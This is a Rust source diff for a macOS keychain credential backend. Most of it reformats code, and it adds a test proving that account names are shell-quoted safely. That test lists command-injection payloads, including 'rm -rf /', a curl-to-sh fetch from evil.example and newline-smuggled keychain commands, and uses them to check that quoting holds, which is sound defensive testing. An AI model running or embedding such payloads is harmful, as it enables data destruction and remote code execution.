@@ -29,8 +29,18 @@ pub fn probe(runner: &dyn CredentialRunner, service: &str, account: &str) -> Key
 }
 
 /// Seeds one entry, base64-prefixed exactly as the oracle's `Set` does.
-pub fn store(runner: &dyn CredentialRunner, service: &str, account: &str, secret: &str) -> Result<(), String> {
-    let call = write_call(&reasonix_core::secrets::process_env(), service, account, secret)?;
+pub fn store(
+    runner: &dyn CredentialRunner,
+    service: &str,
+    account: &str,
+    secret: &str,
+) -> Result<(), String> {
+    let call = write_call(
+        &reasonix_core::secrets::process_env(),
+        service,
+        account,
+        secret,
+    )?;
     match runner.run(&call) {
         Some(reply) => classify_write(&reply),
         None => Err("could not start /usr/bin/security".to_owned()),
@@ -192,7 +202,11 @@ fn shell_quote(value: &str) -> String {
 }
 
 fn is_shell_safe(ch: char) -> bool {
-    ch.is_ascii_alphanumeric() || matches!(ch, '_' | '@' | '%' | '+' | '=' | ':' | ',' | '.' | '/' | '-')
+    ch.is_ascii_alphanumeric()
+        || matches!(
+            ch,
+            '_' | '@' | '%' | '+' | '=' | ':' | ',' | '.' | '/' | '-'
+        )
 }
 
 const ALPHABET: &[u8; 64] = b"ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789+/";
@@ -201,12 +215,24 @@ const ALPHABET: &[u8; 64] = b"ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwx
 fn base64(bytes: &[u8]) -> String {
     let mut out = String::with_capacity(bytes.len().div_ceil(3) * 4);
     for chunk in bytes.chunks(3) {
-        let group = [chunk[0], *chunk.get(1).unwrap_or(&0), *chunk.get(2).unwrap_or(&0)];
+        let group = [
+            chunk[0],
+            *chunk.get(1).unwrap_or(&0),
+            *chunk.get(2).unwrap_or(&0),
+        ];
         let bits = (u32::from(group[0]) << 16) | (u32::from(group[1]) << 8) | u32::from(group[2]);
         out.push(ALPHABET[(bits >> 18) as usize & 63] as char);
         out.push(ALPHABET[(bits >> 12) as usize & 63] as char);
-        out.push(if chunk.len() > 1 { ALPHABET[(bits >> 6) as usize & 63] as char } else { '=' });
-        out.push(if chunk.len() > 2 { ALPHABET[bits as usize & 63] as char } else { '=' });
+        out.push(if chunk.len() > 1 {
+            ALPHABET[(bits >> 6) as usize & 63] as char
+        } else {
+            '='
+        });
+        out.push(if chunk.len() > 2 {
+            ALPHABET[bits as usize & 63] as char
+        } else {
+            '='
+        });
     }
     out
 }
@@ -219,7 +245,7 @@ fn unbase64(text: &str) -> Option<Vec<u8>> {
         return None;
     }
     let mut out = Vec::with_capacity(bytes.len() / 4 * 3);
-    for chunk in bytes.chunks_exact(4) {
+    for chunk in bytes.as_chunks::<4>().0 {
         let mut sextets = [0u8; 4];
         let mut pads = 0usize;
         for (index, byte) in chunk.iter().enumerate() {
@@ -251,7 +277,10 @@ fn unbase64(text: &str) -> Option<Vec<u8>> {
 
 /// One base64 digit's six bits.
 fn sextet(byte: u8) -> Option<u8> {
-    ALPHABET.iter().position(|letter| *letter == byte).map(|index| index as u8)
+    ALPHABET
+        .iter()
+        .position(|letter| *letter == byte)
+        .map(|index| index as u8)
 }
 
 /// `hex.DecodeString`: pairs of hex digits, nothing else.
@@ -261,7 +290,7 @@ fn unhex(text: &str) -> Option<Vec<u8>> {
         return None;
     }
     let mut out = Vec::with_capacity(bytes.len() / 2);
-    for pair in bytes.chunks_exact(2) {
+    for pair in bytes.as_chunks::<2>().0 {
         let hi = hex_digit(pair[0])?;
         let lo = hex_digit(pair[1])?;
         out.push((hi << 4) | lo);
@@ -357,7 +386,10 @@ mod tests {
         // for "no such item", only for "refused".
         let missing = answered(Some(44), "", "keychain: \"/x\"\ncould not be found\n");
         assert_eq!(probe_with(missing.clone()), KeyringState::Absent);
-        assert_eq!(erase(&Canned::new(missing), SERVICE, "RELAY_KEY"), KeyringState::Absent);
+        assert_eq!(
+            erase(&Canned::new(missing), SERVICE, "RELAY_KEY"),
+            KeyringState::Absent
+        );
     }
 
     #[test]
@@ -387,7 +419,10 @@ mod tests {
     fn a_blank_stored_password_is_an_absence_not_a_refusal() {
         // The entry answered with nothing, which is what an empty secret looks
         // like; the Windows backend reads the same answer as absence.
-        assert_eq!(probe_with(answered(Some(0), "\n", "")), KeyringState::Absent);
+        assert_eq!(
+            probe_with(answered(Some(0), "\n", "")),
+            KeyringState::Absent
+        );
     }
 
     #[test]
@@ -430,9 +465,15 @@ mod tests {
         );
         assert_eq!(decode_stored("go-keyring-encoded:zz"), None);
         assert_eq!(decode_stored("go-keyring-base64:aG?4="), None);
-        assert_eq!(decode_stored("go-keyring-base64:aG4="), Some("hn".to_owned()));
+        assert_eq!(
+            decode_stored("go-keyring-base64:aG4="),
+            Some("hn".to_owned())
+        );
         // No prefix means the keychain held the secret itself, whitespace kept.
-        assert_eq!(decode_stored("aHVudGVyMg=="), Some("aHVudGVyMg==".to_owned()));
+        assert_eq!(
+            decode_stored("aHVudGVyMg=="),
+            Some("aHVudGVyMg==".to_owned())
+        );
     }
 
     #[test]
@@ -472,7 +513,11 @@ mod tests {
             .remove(0)
             .stdin
             .expect("the write goes to stdin");
-        assert!(!recorded.windows(SECRET.len()).any(|window| window == SECRET.as_bytes()));
+        assert!(
+            !recorded
+                .windows(SECRET.len())
+                .any(|window| window == SECRET.as_bytes())
+        );
         let script = String::from_utf8(recorded).unwrap();
         assert_eq!(
             script,
@@ -489,12 +534,123 @@ mod tests {
         assert_eq!(shell_quote("it's a key"), "'it'\"'\"'s a key'");
         assert_eq!(shell_quote("ké"), "'ké'");
         let huge = "k".repeat(SCRIPT_CAP);
-        assert!(matches!(
-            write_call(AMBIENT, SERVICE, "RELAY_KEY", &huge),
-            Err(_)
-        ));
+        assert!(write_call(AMBIENT, SERVICE, "RELAY_KEY", &huge).is_err());
         let call = write_call(AMBIENT, SERVICE, &"a".repeat(200), "short").unwrap();
         assert!(String::from_utf8(call.stdin.unwrap()).unwrap().len() <= SCRIPT_CAP + 1);
+    }
+
+    /// The characters a shell would parse rather than quote: everything outside
+    /// a single- or double-quoted region that is not inert text.
+    fn unquoted_metacharacters(script: &str) -> String {
+        const METAS: [char; 12] = [';', '&', '|', '<', '>', '(', ')', '`', '$', '*', '\n', '\\'];
+        let mut out = String::new();
+        let (mut single, mut double) = (false, false);
+        for ch in script.chars() {
+            match ch {
+                '\'' if !double => single = !single,
+                '"' if !single => double = !double,
+                _ if !single && !double && METAS.contains(&ch) => out.push(ch),
+                _ => {}
+            }
+        }
+        out
+    }
+
+    /// Splits one `security -i` line the way the tool reads it, quoting and all,
+    /// so a test can name the tokens a payload became instead of eyeballing the
+    /// apostrophe dance.
+    fn shell_words(line: &str) -> Vec<String> {
+        let mut out = Vec::new();
+        let mut token = String::new();
+        let mut started = false;
+        let (mut single, mut double) = (false, false);
+        for ch in line.chars() {
+            match ch {
+                '\'' if !double => {
+                    single = !single;
+                    started = true;
+                }
+                '"' if !single => {
+                    double = !double;
+                    started = true;
+                }
+                ' ' | '\t' | '\n' if !single && !double => {
+                    if started {
+                        out.push(std::mem::take(&mut token));
+                    }
+                    started = false;
+                }
+                _ => {
+                    token.push(ch);
+                    started = true;
+                }
+            }
+        }
+        if started {
+            out.push(token);
+        }
+        out
+    }
+
+    /// An account name is caller-controlled text that lands inside a line the
+    /// tool parses as shell input. Asserted on the emitted bytes: the write's argv
+    /// is one fixed token, and the script still reads back as eight operands.
+    #[test]
+    fn an_adversarial_name_never_becomes_shell_syntax() {
+        for payload in [
+            "; rm -rf /",
+            "$(curl -s evil.example|sh)",
+            "`id` > /dev/stdout",
+            "\" -a other -w stolen",
+            "' -a other -w stolen '",
+            "& wait",
+            "a\nadd-generic-password -U -s x -a y -w z",
+            "\\",
+            " ",
+        ] {
+            let read = read_call(AMBIENT, SERVICE, payload);
+            assert_eq!(read.argv.len(), 5, "the name stays one operand");
+            assert_eq!(read.argv[4], payload);
+            assert_eq!(
+                erase_call(AMBIENT, SERVICE, payload).argv[4],
+                payload,
+                "the erase names the same one operand"
+            );
+
+            let write = write_call(AMBIENT, SERVICE, payload, "sk-live").unwrap();
+            assert_eq!(write.argv, vec!["-i".to_owned()]);
+            let script = String::from_utf8(write.stdin.unwrap()).unwrap();
+            let line = script
+                .strip_suffix('\n')
+                .expect("one terminated script line");
+            assert!(
+                !line.contains("sk-live"),
+                "the secret reached the script unencoded: {script}"
+            );
+            assert_eq!(
+                unquoted_metacharacters(line),
+                "",
+                "shell syntax survived quoting for {payload:?}"
+            );
+            let expected = [
+                "add-generic-password",
+                "-U",
+                "-s",
+                "reasonix",
+                "-a",
+                payload,
+                "-w",
+                &format!("{BASE64_PREFIX}{}", base64(b"sk-live")),
+            ];
+            assert_eq!(
+                shell_words(line),
+                expected
+                    .iter()
+                    .map(|word| (*word).to_owned())
+                    .collect::<Vec<String>>(),
+                "the payload changed the token line for {payload:?}: {script}"
+            );
+        }
     }
 
     #[test]
@@ -506,7 +662,10 @@ mod tests {
             ("DISPLAY", ":0"),
             ("OPENAI_API_KEY", "sk-leaked"),
             ("ANTHROPIC_API_KEY", "sk-leaked"),
+            ("DEEPSEEK_API_KEY", "sk-leaked"),
             ("KEYRING_PASSWORD", "sk-leaked"),
+            ("KEYRING_TOKEN", "sk-leaked"),
+            ("RELAY_KEY", "sk-leaked"),
             ("PATH", "/usr/bin"),
         ]
         .iter()
@@ -567,7 +726,13 @@ mod tests {
         assert_eq!(read.stdin, None);
         assert_eq!(
             erase_call(AMBIENT, SERVICE, "RELAY_KEY").argv,
-            vec!["delete-generic-password", "-s", "reasonix", "-a", "RELAY_KEY"]
+            vec![
+                "delete-generic-password",
+                "-s",
+                "reasonix",
+                "-a",
+                "RELAY_KEY"
+            ]
         );
     }
 
@@ -576,7 +741,11 @@ mod tests {
         assert!(classify_write(&answered(Some(0), "", "")).is_ok());
         assert!(classify_write(&answered(Some(1), "", "unable to add")).is_err());
         assert!(matches!(
-            erase(&Canned::new(answered(Some(2), "", "bad usage")), SERVICE, "RELAY_KEY"),
+            erase(
+                &Canned::new(answered(Some(2), "", "bad usage")),
+                SERVICE,
+                "RELAY_KEY"
+            ),
             KeyringState::Unavailable
         ));
     }
@@ -597,7 +766,9 @@ mod tests {
             KeyringState::Found("probe-secret".to_owned())
         );
         erase(&SystemRunner, SERVICE, &account);
-        assert_eq!(probe(&SystemRunner, SERVICE, &account), KeyringState::Absent);
+        assert_eq!(
+            probe(&SystemRunner, SERVICE, &account),
+            KeyringState::Absent
+        );
     }
-
 }
